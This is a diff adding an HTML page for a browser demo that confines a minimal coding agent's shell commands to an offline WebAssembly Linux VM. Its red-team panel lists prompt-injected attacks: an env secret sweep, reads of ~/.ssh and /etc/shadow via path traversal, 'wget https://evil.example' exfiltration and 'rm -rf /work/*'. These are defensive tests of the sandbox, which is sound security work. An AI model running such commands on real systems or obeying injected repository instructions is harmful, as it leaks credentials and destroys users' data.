@@ -1,0 +1,486 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Pi Sandboxed VM Harness — Minimalist 4-Tool Coding Agent in Linux 7.x WebAssembly</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500&family=Newsreader:opsz,wght@6..72,500;6..72,600&display=swap">
+  <link rel="stylesheet" href="/styles.css">
+  <script type="module" src="/app.js"></script>
+</head>
+<body>
+  <header class="topbar">
+    <div class="container topbar-inner">
+      <nav class="breadcrumb" aria-label="Primary essays and specifications">
+        <a href="https://aifoc.us/the-browser-is-the-sandbox/" target="_blank" rel="noopener noreferrer">aifoc.us / The Browser Is the Sandbox</a>
+        <span class="sep" aria-hidden="true">/</span>
+        <a href="https://aifoc.us/extensible-web-apps/" target="_blank" rel="noopener noreferrer">Extensible Web Apps</a>
+        <span class="sep" aria-hidden="true">·</span>
+        <a href="https://github.com/PaulKinlan/pi-sandboxed-vm-harness" target="_blank" rel="noopener noreferrer">GitHub</a>
+        <span class="sep" aria-hidden="true">·</span>
+        <a href="https://pi.dev/" target="_blank" rel="noopener noreferrer">pi.dev</a>
+        <span class="sep" aria-hidden="true">·</span>
+        <a href="https://unkernel.dev/" target="_blank" rel="noopener noreferrer">unkernel.dev</a>
+      </nav>
+      <div class="status-pills" aria-live="polite">
+        <span id="vm-status-pill" class="pill pill-warn">VM: Idle</span>
+        <span id="net-status-pill" class="pill pill-ok">Guest Net: Offline</span>
+        <span id="backend-status-pill" class="pill pill-info">Backend: Scripted Pi Loop</span>
+      </div>
+    </div>
+  </header>
+
+  <main class="container page-main">
+    <section class="hero" aria-labelledby="page-title">
+      <p class="kicker">Browser-Delivered VMs · Minimalist Pi-Style Agent in Linux 7.x</p>
+      <h1 id="page-title">Pi Sandboxed VM Harness</h1>
+      <p class="lede">
+        Coding agents that invoke shell commands directly on a developer workstation share every host environment variable, SSH key, and outbound socket. Modeled on Mario Zechner's minimalist <a href="https://pi.dev/" target="_blank" rel="noopener noreferrer"><code>pi</code></a> architecture, this harness exposes exactly <strong>4 core tools</strong> (<code>read</code>, <code>write</code>, <code>edit</code>, <code>bash</code>), a <strong>tree-structured branching session</strong>, and <strong>SHA-256 digest-pinned extensions</strong>—while running every shell command inside an offline <a href="https://unkernel.dev/" target="_blank" rel="noopener noreferrer">Unkernel</a> Linux 7.x Dedicated Worker (<code>112 MiB</code> RAM, <code>net: undefined</code>, 9p <code>MemoryFs</code> at <code>/work</code>) with zero API keys inside the guest.
+      </p>
+    </section>
+
+    <section class="why-callout" aria-label="Why this matters, what it opens up, and how the tests work">
+      <div class="why-callout-grid">
+        <div class="why-callout-item">
+          <span class="why-label">Why this matters</span>
+          <p>When an agent runs <code>bash</code> on your host machine, prompt injection in a repository file or build script can inspect <code>env</code> for API keys, read <code>~/.ssh</code>, exfiltrate source code, or wipe local folders. Moving the execution loop into an offline browser-delivered Linux 7.x kernel isolates tool execution while keeping model inference and credentials outside the VM.</p>
+        </div>
+        <div class="why-callout-item">
+          <span class="why-label">What this opens up</span>
+          <p>Zero-install coding agent sandboxes delivered by URL: inspect unfamiliar repositories, run real POSIX <code>awk</code>/<code>sed</code>/<code>sh</code> test suites, branch or rewind tool sessions across workspace snapshots, pin custom extensions by SHA-256 digest, and roll back destructive guest commands byte-for-byte in one click.</p>
+        </div>
+        <div class="why-callout-item">
+          <span class="why-label">How the tests work</span>
+          <p>Click <strong>Boot Linux 7.x VM &amp; Run 4-Tool Pi Loop</strong> to watch <code>read</code>, failing <code>bash</code>, surgical <code>edit</code>, and passing <code>bash</code> record into an interactive Session Tree. Then verify <strong>SHA-256 Extension Integrity</strong>, execute <strong>4 Hostile Repo Red-Team Attacks</strong> (including <code>rm -rf /work/*</code>) with <strong>1-Click Pre-Task Rollback</strong>, and review the native compatibility matrix.</p>
+        </div>
+      </div>
+    </section>
+
+    <nav class="lab-jump-bar" aria-label="Quick section navigation">
+      <a class="jump-pill jump-pill-demo" href="#live-demo">&#9654; Live Interactive Demo</a>
+      <a class="jump-pill jump-pill-code" href="#developer-code">&lt;/&gt; How This Is Set Up</a>
+    </nav>
+
+    <div id="live-demo" class="live-demo-anchor" tabindex="-1"></div>
+
+    <!-- Control Bar: VM Lifecycle + Model Reasoning Backend (Outside Guest VM) -->
+    <section class="panel control-panel" aria-labelledby="runtime-heading">
+      <div class="panel-header">
+        <div>
+          <h2 id="runtime-heading">Guest Linux 7.x Runtime &amp; External Model Backend</h2>
+          <p class="panel-sub">
+            Model inference runs in the host tab—never inside Linux. Guest <code>env</code> contains zero API keys and <code>net: undefined</code> disables outbound sockets.
+          </p>
+        </div>
+        <div class="btn-group">
+          <button type="button" id="boot-vm-btn" class="primary-btn">Boot Linux 7.x VM</button>
+          <button type="button" id="reboot-vm-btn" class="secondary-btn">Fresh Ephemeral VM</button>
+        </div>
+      </div>
+
+      <div class="runtime-meta-bar" id="vm-meta-bar" aria-live="polite">
+        <div class="meta-chip">
+          <span class="meta-label">Kernel</span>
+          <code id="meta-kernel">Not booted yet (unkernel 0.3.0-261202-b033dc7)</code>
+        </div>
+        <div class="meta-chip">
+          <span class="meta-label">Boot Time</span>
+          <code id="meta-boot-ms">—</code>
+        </div>
+        <div class="meta-chip">
+          <span class="meta-label">Memory / Net</span>
+          <code>112 MiB · net: undefined</code>
+        </div>
+        <div class="meta-chip">
+          <span class="meta-label">Pre-Task /work SHA-256</span>
+          <code id="meta-pretask-hash">—</code>
+        </div>
+      </div>
+
+      <div class="backend-selector">
+        <span class="field-label">Model Reasoning Backend (Host Tab Only — Zero Keys in Guest VM):</span>
+        <div class="backend-options" role="radiogroup" aria-label="Model reasoning backend">
+          <label class="backend-radio">
+            <input type="radio" name="model-backend" value="scripted" checked>
+            <span>Deterministic Scripted Pi Loop (No Keys)</span>
+          </label>
+          <label class="backend-radio">
+            <input type="radio" name="model-backend" value="port-authority">
+            <span>Port Authority AI Router (<code>llmchannel.dev</code>)</span>
+          </label>
+          <label class="backend-radio">
+            <input type="radio" name="model-backend" value="chrome-ai">
+            <span>Chrome Built-in <code>LanguageModel</code></span>
+          </label>
+          <label class="backend-radio">
+            <input type="radio" name="model-backend" value="ollama">
+            <span>Local Ollama (<code>localhost:11434</code>)</span>
+          </label>
+        </div>
+
+        <div class="backend-extra-controls">
+          <button type="button" id="connect-pa-btn" class="secondary-btn" hidden>Connect Port Authority</button>
+          <span id="pa-iframe-warning" class="inline-warn" hidden>
+            Port Authority refuses nested iframes for origin security. Open this lab full screen, or select Scripted Pi Loop / Chrome AI / Ollama.
+          </span>
+          <div id="ollama-controls" class="inline-inputs" hidden>
+            <label class="compact-field">
+              <span>Model</span>
+              <input id="ollama-model" type="text" value="qwen2.5:7b" autocomplete="off">
+            </label>
+            <label class="compact-field">
+              <span>Endpoint</span>
+              <input id="ollama-url" type="url" value="http://localhost:11434/v1/chat/completions" autocomplete="off">
+            </label>
+          </div>
+          <span id="backend-detail-msg" class="inline-status" aria-live="polite">Ready: deterministic 4-tool loop runs immediately with zero external keys.</span>
+        </div>
+      </div>
+    </section>
+
+    <!-- TEST 1: 4-Tool Pi Loop + Interactive Session Tree + /work 9p MemoryFs -->
+    <section class="panel" aria-labelledby="test-1-heading">
+      <div class="panel-header">
+        <div>
+          <span class="test-eyebrow">Interactive Test 1</span>
+          <h2 id="test-1-heading">4-Tool Pi Loop on Real Linux 7.x &amp; Branching Session Tree</h2>
+          <p class="panel-sub">
+            Executes <code>read</code> (<code>/work/calc.awk</code>) → <code>bash</code> (<code>sh /work/run-tests.sh</code> → <strong>FAIL</strong>) → surgical <code>edit</code> (fix <code>qty &gt; 5</code> → <code>qty &gt;= 5</code>) → <code>bash</code> (<code>sh /work/run-tests.sh</code> → <strong>PASS</strong>), recording each turn as a rewindable, branchable node in the Session Tree.
+          </p>
+        </div>
+        <span id="test-suite-pill" class="pill pill-warn">Tests: Not Run</span>
+      </div>
+
+      <div class="action-bar">
+        <button type="button" id="run-pi-loop-btn" class="primary-btn">Run Full 4-Tool Pi Loop</button>
+        <button type="button" id="step-pi-turn-btn" class="secondary-btn">Step Next Pi Turn</button>
+        <button type="button" id="reset-session-btn" class="secondary-btn">Reset Session &amp; Workspace</button>
+        <span id="loop-status-msg" class="inline-status" aria-live="polite"></span>
+      </div>
+
+      <div class="split-workbench">
+        <div class="workbench-pane">
+          <div class="pane-head">
+            <h3>Mounted <code>/work</code> 9p <code>MemoryFs</code></h3>
+            <span id="current-hash-badge" class="mono-badge">SHA-256: —</span>
+          </div>
+          <div id="work-file-tabs" class="file-tabs" role="tablist" aria-label="Workspace files"></div>
+          <pre tabindex="0" class="code-view compact-pre"><code id="work-file-viewer" data-lang="auto">Boot the VM or run the 4-Tool Pi Loop to inspect /work files mounted over 9p.</code></pre>
+
+          <details class="manual-tool-drawer">
+            <summary>Manual Tool Console (<code>read</code> / <code>write</code> / <code>edit</code> / <code>bash</code> on Active Branch)</summary>
+            <form id="manual-tool-form" class="tool-form">
+              <div class="tool-form-row">
+                <label class="compact-field">
+                  <span>Tool</span>
+                  <select id="manual-tool-name">
+                    <option value="bash">bash</option>
+                    <option value="read">read</option>
+                    <option value="edit">edit</option>
+                    <option value="write">write</option>
+                  </select>
+                </label>
+                <label class="compact-field grow-field">
+                  <span>Path or Shell Command</span>
+                  <input id="manual-tool-input" type="text" value="sh /work/run-tests.sh" autocomplete="off">
+                </label>
+                <button type="submit" class="primary-btn">Execute</button>
+              </div>
+              <div id="manual-extra-fields" class="tool-extra-fields" hidden>
+                <label class="compact-field">
+                  <span id="manual-old-label">oldText / Content</span>
+                  <textarea id="manual-old-text" rows="2"></textarea>
+                </label>
+                <label class="compact-field" id="manual-new-wrap">
+                  <span>newText</span>
+                  <textarea id="manual-new-text" rows="2"></textarea>
+                </label>
+              </div>
+            </form>
+          </details>
+        </div>
+
+        <div class="workbench-pane">
+          <div class="pane-head">
+            <h3>Interactive Session Tree</h3>
+            <span id="active-branch-badge" class="mono-badge">branch: main</span>
+          </div>
+          <div id="session-tree-list" class="session-tree" role="region" aria-label="Session tree nodes"></div>
+          <div class="turn-detail-wrap">
+            <div class="pane-head">
+              <h3>Selected Turn Output</h3>
+              <span id="selected-node-badge" class="mono-badge">node: —</span>
+            </div>
+            <pre tabindex="0" class="code-view compact-pre"><code id="turn-detail-code" data-lang="auto">Select any node in the Session Tree to inspect its tool arguments, diff, stdout/stderr, and workspace SHA-256.</code></pre>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- TEST 2: SHA-256 Digest-Pinned Extension Integrity Check -->
+    <section class="panel" aria-labelledby="test-2-heading">
+      <div class="panel-header">
+        <div>
+          <span class="test-eyebrow">Interactive Test 2</span>
+          <h2 id="test-2-heading">SHA-256 Digest-Pinned Extension Integrity Check</h2>
+          <p class="panel-sub">
+            Extensions extend Pi's 4 core tools with custom helpers (here <code>csv_audit</code>), but only after host-side <code>crypto.subtle.digest("SHA-256")</code> matches the pinned manifest digest. A 1-byte tamper is rejected before tool registration.
+          </p>
+        </div>
+        <span id="ext-status-pill" class="pill pill-warn">Extension: Not Checked</span>
+      </div>
+
+      <div class="action-bar">
+        <button type="button" id="verify-clean-ext-btn" class="primary-btn">1. Verify &amp; Register Pinned <code>csv_audit</code></button>
+        <button type="button" id="verify-tampered-ext-btn" class="danger-btn">2. Attempt 1-Byte Tampered Extension</button>
+        <button type="button" id="run-registered-ext-btn" class="secondary-btn" disabled>3. Run Registered <code>csv_audit</code> in Linux 7.x</button>
+      </div>
+
+      <div class="ext-grid">
+        <div class="ext-card">
+          <h3>Extension Verification Gate</h3>
+          <pre tabindex="0" class="code-view compact-pre"><code id="ext-verify-output" data-lang="auto">Click "1. Verify &amp; Register Pinned csv_audit" or "2. Attempt 1-Byte Tampered Extension" to compare SHA-256 digests.</code></pre>
+        </div>
+        <div class="ext-card">
+          <h3>Extension Execution Output (Inside Guest VM)</h3>
+          <pre tabindex="0" class="code-view compact-pre"><code id="ext-exec-output" data-lang="auto">Once csv_audit passes SHA-256 verification, run it inside Linux 7.x to audit /work/data.csv.</code></pre>
+        </div>
+      </div>
+    </section>
+
+    <!-- TEST 3: Hostile Repo Red-Team + 1-Click Pre-Task Rollback -->
+    <section class="panel" aria-labelledby="test-3-heading">
+      <div class="panel-header">
+        <div>
+          <span class="test-eyebrow">Interactive Test 3</span>
+          <h2 id="test-3-heading">Hostile Repo Red-Team (4 Live Attacks in <code>bash</code> + Instant Rollback)</h2>
+          <p class="panel-sub">
+            Simulates prompt-injected shell commands running directly inside the guest Linux 7.x VM: (a) <code>env</code> secret sweep, (b) <code>~/.ssh</code> / <code>/etc/shadow</code> &amp; path traversal, (c) <code>wget https://evil.example</code>, and (d) destructive <code>rm -rf /work/*</code>—followed by <strong>1-Click Pre-Task Rollback</strong> restoring <code>/work</code> byte-for-byte.
+          </p>
+        </div>
+        <span id="redteam-status-pill" class="pill pill-warn">Red-Team: Idle</span>
+      </div>
+
+      <div class="action-bar">
+        <button type="button" id="redteam-all-btn" class="danger-btn">Run All 4 Live Attacks</button>
+        <button type="button" id="redteam-env-btn" class="secondary-btn">(a) env Sweep</button>
+        <button type="button" id="redteam-ssh-btn" class="secondary-btn">(b) ~/.ssh &amp; Traversal</button>
+        <button type="button" id="redteam-net-btn" class="secondary-btn">(c) wget Exfil</button>
+        <button type="button" id="redteam-rm-btn" class="secondary-btn">(d) rm -rf /work/*</button>
+        <button type="button" id="rollback-btn" class="primary-btn">1-Click Pre-Task Rollback</button>
+      </div>
+
+      <div class="rollback-proof-bar" id="rollback-proof-bar" aria-live="polite">
+        <div class="proof-item">
+          <span class="meta-label">Pre-Task Baseline SHA-256</span>
+          <code id="proof-baseline-hash">—</code>
+        </div>
+        <div class="proof-item">
+          <span class="meta-label">Current /work SHA-256</span>
+          <code id="proof-current-hash">—</code>
+        </div>
+        <div class="proof-item">
+          <span class="meta-label">Integrity Status</span>
+          <span id="proof-match-pill" class="pill pill-warn">Awaiting boot</span>
+        </div>
+      </div>
+
+      <div id="redteam-results" class="redteam-grid" aria-live="polite">
+        <article class="attack-card">
+          <h3>(a) Guest <code>env</code> Secret Sweep</h3>
+          <p class="attack-verdict">Not run yet.</p>
+          <pre tabindex="0" class="code-view compact-pre"><code data-lang="auto">Runs `env` inside Linux 7.x and scans for API keys, tokens, or credentials.</code></pre>
+        </article>
+        <article class="attack-card">
+          <h3>(b) <code>~/.ssh</code>, <code>/etc/shadow</code> &amp; Traversal</h3>
+          <p class="attack-verdict">Not run yet.</p>
+          <pre tabindex="0" class="code-view compact-pre"><code data-lang="auto">Tests path guard on `/work/../../etc/shadow` plus guest `/root/.ssh` and `/etc/shadow`.</code></pre>
+        </article>
+        <article class="attack-card">
+          <h3>(c) Outbound <code>wget https://evil.example</code></h3>
+          <p class="attack-verdict">Not run yet.</p>
+          <pre tabindex="0" class="code-view compact-pre"><code data-lang="auto">Attempts HTTPS exfiltration with guest `net: undefined`.</code></pre>
+        </article>
+        <article class="attack-card">
+          <h3>(d) Destructive <code>rm -rf /work/*</code></h3>
+          <p class="attack-verdict">Not run yet.</p>
+          <pre tabindex="0" class="code-view compact-pre"><code data-lang="auto">Wipes `/work` inside guest 9p MemoryFs so you can verify 1-Click Pre-Task Rollback.</code></pre>
+        </article>
+      </div>
+    </section>
+
+    <!-- TEST 4: Browser VM vs Native Pi CLI Compatibility Matrix -->
+    <section class="panel" aria-labelledby="test-4-heading">
+      <div class="panel-header">
+        <div>
+          <span class="test-eyebrow">Interactive Test 4</span>
+          <h2 id="test-4-heading">Browser VM vs. Native Pi CLI Compatibility Matrix</h2>
+          <p class="panel-sub">
+            Exact boundary between what runs today inside the bundled ~12.8 MB <code>unkernel.wasm</code> BusyBox image versus what requires a mounted Alpine/Debian EROFS distro, a Wisp WebSocket network proxy, or cross-origin isolation.
+          </p>
+        </div>
+        <div class="btn-group" role="group" aria-label="Filter compatibility matrix">
+          <button type="button" class="secondary-btn filter-btn is-active" data-matrix-filter="all">All</button>
+          <button type="button" class="secondary-btn filter-btn" data-matrix-filter="ready">Runs Today</button>
+          <button type="button" class="secondary-btn filter-btn" data-matrix-filter="needs-distro">Needs Distro / Proxy</button>
+        </div>
+      </div>
+
+      <div class="table-wrap">
+        <table class="compat-table">
+          <thead>
+            <tr>
+              <th scope="col">Capability</th>
+              <th scope="col">Status</th>
+              <th scope="col">Browser VM (Unkernel Linux 7.x)</th>
+              <th scope="col">Native Pi CLI</th>
+              <th scope="col">Platform Requirement</th>
+            </tr>
+          </thead>
+          <tbody id="compat-table-body"></tbody>
+        </table>
+      </div>
+    </section>
+
+    <!-- Architecture Diagram (@container arch-diagram) -->
+    <section class="panel arch-section" aria-labelledby="arch-heading">
+      <div class="panel-header">
+        <div>
+          <h2 id="arch-heading">Trust Boundary Architecture</h2>
+          <p class="panel-sub">Credentials and model inference stay outside the Linux kernel; only structured 4-tool RPC frames cross the Worker boundary.</p>
+        </div>
+      </div>
+      <div class="arch-container">
+        <div class="arch-diagram">
+          <div class="arch-zone arch-zone-host">
+            <span class="arch-zone-label">Host Browser Tab (Model &amp; Policy Plane)</span>
+            <ul class="arch-list">
+              <li><strong>Model Router:</strong> Scripted Loop, Port Authority, Chrome AI, or Ollama</li>
+              <li><strong>Session Tree:</strong> Branching turn log + SHA-256 workspace checkpoints</li>
+              <li><strong>Extension Gate:</strong> <code>SubtleCrypto</code> SHA-256 verification before registration</li>
+              <li><strong>Path Guard:</strong> Confines <code>read</code>/<code>write</code>/<code>edit</code> strictly inside <code>/work</code></li>
+            </ul>
+          </div>
+          <div class="arch-bridge" aria-label="Worker message boundary">
+            <span class="arch-arrow-label">postMessage RPC</span>
+            <code>read | write | edit | bash</code>
+            <span class="arch-chip">0 API keys sent</span>
+          </div>
+          <div class="arch-zone arch-zone-guest">
+            <span class="arch-zone-label">Dedicated Worker (Unkernel Linux 7.x Guest)</span>
+            <ul class="arch-list">
+              <li><strong>Kernel:</strong> Linux 7.x compiled to <code>unkernel.wasm</code> (<code>112 MiB</code> RAM)</li>
+              <li><strong>Network:</strong> <code>net: undefined</code> (no NIC, outbound sockets unreachable)</li>
+              <li><strong>Filesystem:</strong> Ephemeral initramfs + 9p <code>MemoryFs</code> mounted at <code>/work</code></li>
+              <li><strong>Rollback:</strong> Byte-for-byte pre-task restore verified by SHA-256</li>
+            </ul>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Collapsible Glossary Panel inside #live-demo -->
+    <details class="glossary-panel">
+      <summary>Glossary &amp; Primary Specifications</summary>
+      <dl class="glossary-list">
+        <div class="glossary-entry">
+          <dt><a href="https://pi.dev/" target="_blank" rel="noopener noreferrer">Pi Minimalist Coding Agent</a></dt>
+          <dd>Mario Zechner's minimalist agent architecture centered on 4 tools (<code>read</code>, <code>write</code>, <code>edit</code>, <code>bash</code>), tree-structured sessions, and explicit extension loading.</dd>
+        </div>
+        <div class="glossary-entry">
+          <dt><a href="https://unkernel.dev/" target="_blank" rel="noopener noreferrer">Unkernel (Linux 7.x on WebAssembly)</a></dt>
+          <dd>A real Linux 7.x kernel with MMU, <code>fork()</code>, <code>/proc</code>, and 9p mounts compiled to a single <code>unkernel.wasm</code> module running unmodified aarch64 binaries in browser Workers.</dd>
+        </div>
+        <div class="glossary-entry">
+          <dt><a href="https://github.com/WebAssembly/js-promise-integration" target="_blank" rel="noopener noreferrer">WebAssembly JSPI (<code>WebAssembly.Suspending</code>)</a></dt>
+          <dd>JavaScript Promise Integration allows compiled kernel syscalls and I/O traps in WebAssembly to suspend cleanly on async browser APIs without blocking the tab.</dd>
+        </div>
+        <div class="glossary-entry">
+          <dt><a href="https://docs.kernel.org/filesystems/9p.html" target="_blank" rel="noopener noreferrer">Plan 9 (9p) Host Mount &amp; <code>MemoryFs</code></a></dt>
+          <dd>Virtual filesystem protocol used by Unkernel over vsock to mount a host-managed in-memory file tree at <code>/work</code> without exposing host disks.</dd>
+        </div>
+        <div class="glossary-entry">
+          <dt><a href="https://developer.mozilla.org/en-US/docs/Web/API/SubtleCrypto/digest" target="_blank" rel="noopener noreferrer"><code>SubtleCrypto.digest("SHA-256")</code></a></dt>
+          <dd>Browser cryptographic hash API used both to verify digest-pinned extensions before registration and to prove byte-for-byte workspace rollback.</dd>
+        </div>
+        <div class="glossary-entry">
+          <dt><a href="https://port-authority.dev/ai-router/" target="_blank" rel="noopener noreferrer">Port Authority AI Router (<code>llmchannel.dev</code>)</a></dt>
+          <dd>Browser <code>MessagePort</code> router that grants OpenAI-compatible inference access to a user's chosen model without handing raw API keys to the page or guest VM.</dd>
+        </div>
+      </dl>
+    </details>
+
+    <!-- Developer Blueprint -->
+    <section id="developer-code" class="dev-blueprint" aria-label="How this lab is set up and developer code blueprint">
+      <div class="blueprint-header">
+        <span class="blueprint-eyebrow">How This Is Set Up</span>
+        <h2>4-Tool Pi Harness Over an Offline Unkernel Dedicated Worker</h2>
+        <p class="blueprint-intro">Splitting model orchestration and session history in the host tab from real Linux 7.x shell execution inside <code>public/pi-vm-worker.js</code>.</p>
+        <div class="blueprint-files" aria-label="Real implementation source files">
+          <span class="blueprint-files-label">Real source files:</span>
+          <a class="blueprint-file-link" href="https://github.com/PaulKinlan/pi-sandboxed-vm-harness/blob/main/public/lib/pi-tools.js" target="_blank" rel="noopener noreferrer">public/lib/pi-tools.js</a>
+          <a class="blueprint-file-link" href="https://github.com/PaulKinlan/pi-sandboxed-vm-harness/blob/main/public/pi-vm-worker.js" target="_blank" rel="noopener noreferrer">public/pi-vm-worker.js</a>
+          <a class="blueprint-file-link" href="https://github.com/PaulKinlan/pi-sandboxed-vm-harness/blob/main/public/app.js" target="_blank" rel="noopener noreferrer">public/app.js</a>
+          <a class="blueprint-file-link" href="https://github.com/PaulKinlan/pi-sandboxed-vm-harness/blob/main/src/worker.ts" target="_blank" rel="noopener noreferrer">src/worker.ts</a>
+          <a class="blueprint-file-link" href="https://github.com/PaulKinlan/pi-sandboxed-vm-harness/blob/main/scripts/copy-unkernel.mjs" target="_blank" rel="noopener noreferrer">scripts/copy-unkernel.mjs</a>
+        </div>
+      </div>
+
+      <div class="blueprint-compare">
+        <div class="blueprint-col">
+          <span class="blueprint-col-label blueprint-label-today">Host CLI Agent (Ambient Authority)</span>
+          <pre class="code-view blueprint-code" tabindex="0"><code data-lang="js">// Child process inherits host env, SSH keys, filesystem, and network
+const res = execSync(toolArgs.command, {
+  cwd: process.cwd(),
+  env: process.env, // Exposes OPENAI_API_KEY, AWS_SECRET_ACCESS_KEY, ...
+});
+// Prompt-injected `rm -rf` or `curl` mutates host disk and exfiltrates secrets.</code></pre>
+        </div>
+        <div class="blueprint-col">
+          <span class="blueprint-col-label blueprint-label-future">Sandboxed Browser VM Pi Harness</span>
+          <pre class="code-view blueprint-code" tabindex="0"><code data-lang="js">// public/pi-vm-worker.js — isolated Linux 7.x with 0 host keys &amp; no network
+const workFs = new MemoryFs(SEEDED_PROJECT_FILES);
+const vm = await createKernel({
+  memoryMiB: 112,
+  mounts: { "/work": workFs },
+  net: undefined, // Outbound sockets unreachable at kernel level
+});
+const res = await vm.exec("sh", ["-c", command], { cwd: "/work" });</code></pre>
+        </div>
+      </div>
+
+      <details class="blueprint-details">
+        <summary>Digest-Pinned Extension Gate &amp; Surgical Edit Implementation</summary>
+        <pre class="code-view blueprint-code" tabindex="0"><code data-lang="js">// public/lib/pi-tools.js
+const check = await verifyPinnedExtension({
+  name: "csv_audit",
+  source: candidateSource,
+  expectedSha256: PINNED_EXTENSION_SHA256,
+  referenceSource: VERIFIED_EXTENSION_SOURCE,
+});
+if (!check.ok) {
+  throw new Error(check.diffDetail); // Rejected before registration
+}
+
+// Surgical exact-match edit (matches pi's edit tool contract)
+const patch = applySurgicalEdit(
+  currentFileText,
+  '  if (tier == "bulk" && qty &gt; 5) {',
+  '  if (tier == "bulk" && qty &gt;= 5) {'
+);</code></pre>
+      </details>
+    </section>
+  </main>
+
+  <footer class="site-footer">
+    <div class="container footer-inner">
+      <p>
+        Pi Sandboxed VM Harness · Real Linux 7.x via <a href="https://unkernel.dev/" target="_blank" rel="noopener noreferrer">Unkernel</a> in a Dedicated Web Worker ·
+        <a href="https://github.com/PaulKinlan/pi-sandboxed-vm-harness" target="_blank" rel="noopener noreferrer">Source Repository</a>
+      </p>
+    </div>
+  </footer>
+</body>
+</html>
